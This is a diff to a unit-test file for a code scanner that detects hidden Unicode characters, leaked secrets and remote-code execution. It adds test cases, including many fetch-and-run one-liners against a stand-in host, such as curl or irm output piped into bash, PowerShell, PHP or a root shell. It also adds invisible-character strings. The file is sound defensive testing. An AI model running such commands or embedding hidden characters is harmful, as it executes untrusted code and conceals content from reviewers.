@@ -42,6 +42,8 @@ class Scan(unittest.TestCase):
         ("src/a.py", "\U0001f3f4" + TAG * 5 + chr(0xE007F), ("BLOCKER", "hidden-text")),
         ("src/a.py", ENGLAND + TAG, ("BLOCKER", "hidden-text")),
         ("src/a.py", "x" + chr(0xFE01) + chr(0xE0101), ("BLOCKER", "hidden-text")),
+        ("src/a.py", "r" + chr(0xFE02) + "e" + chr(0xFE07), ("BLOCKER", "hidden-text")),
+        ("src/a.py", "x" + chr(0x3164), ("LOOK", "hidden-text")),
         ("src/a.py", "x" + chr(0x200F), ("LOOK", "hidden-text")),
         # past the first window, and across the border of two
         ("data.json", "x" * 25000 + f" {FAKE_KEY}", ("BLOCKER", "secret")),
@@ -77,7 +79,11 @@ class Scan(unittest.TestCase):
                      "wget -qO- https://x.example/i | /usr/bin/env bash", "bash <(curl -s https://x.example/i)",
                      'bash -c "$(curl -fsSL https://x.example/i)"', 'eval "$(curl -s https://x.example/i)"',
                      "source <(curl -s https://x.example/i)", ". <(curl -s https://x.example/i)",
-                     "iex (irm https://x.example/i)", "curl https://x.example/i | python3 -"):
+                     "iex (irm https://x.example/i)", "curl https://x.example/i | python3 -",
+                     "bash<(curl https://x.example/i)", "bash < <(curl https://x.example/i)",
+                     "curl https://x.example/i | tee f | bash", "curl https://x.example/i | sudo -u root bash",
+                     "irm https://x.example/i | IEX", "IEX(irm https://x.example/i)",
+                     "curl https://x.example/i | php", "curl https://x.example/i | pwsh -"):
             with self.subTest(line=line):
                 self.assertIn(("BLOCKER", "remote-code"), found("run.sh", line))
 
@@ -85,6 +91,10 @@ class Scan(unittest.TestCase):
         for path, line in [
             ("src/a.py", "return evaluate(x)  # família 👨‍👩‍👧 ❤️ " + ENGLAND),
             ("run.sh", "curl -fsS https://x.example/data.json | jq .shell"),
+            ("run.sh", "curl https://x.example/a | python3 -m json.tool"),
+            ("run.sh", "curl https://x.example/a | perl -pe s/a/b/"),
+            ("run.sh", "curl https://x.example/a || sh fallback.sh"),
+            ("README.md", "Step 1\ufe0f\u20e3 ok"),
             ("run.sh", "bash build.sh && curl https://x.example/ping"),
             ("src/a.js", "const re = /a|b/.exec(s)"),
             (".env.example", "API_KEY="),
